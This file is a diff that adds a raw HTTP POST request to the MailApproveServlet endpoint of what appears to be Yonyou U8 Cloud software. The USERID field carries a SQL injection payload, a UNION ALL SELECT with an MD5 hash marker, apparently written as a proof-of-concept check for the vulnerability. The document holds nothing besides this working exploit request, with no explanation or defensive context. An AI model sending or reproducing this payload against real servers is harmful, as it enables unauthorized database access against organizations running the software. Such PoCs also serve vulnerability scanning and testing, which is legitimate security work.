@@ -1,0 +1,7 @@
+POST /service/~uap/nc.bs.pf.pub.MailApproveServlet HTTP/1.1
+Host: 
+User-Agent: Mozilla/5.0 (Windows NT 10.0; WOW64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/71.0.3578.98 Safari/537.36
+Content-Length: 291
+Content-Type: application/x-www-form-urlencoded
+
+NEEDDISPATCH=&BILLID=1&BILLTYPE=BJ&USERID=admin'%20UNION%20ALL%20SELECT%20NULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2Csys.fn_sqlvarbasetostr(HashBytes('MD5'%2C'arqppmjl'))%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL--%20dXRM&PASSWORD=admin&RESULT=APPROVED&DATASOURCE=U8cloud
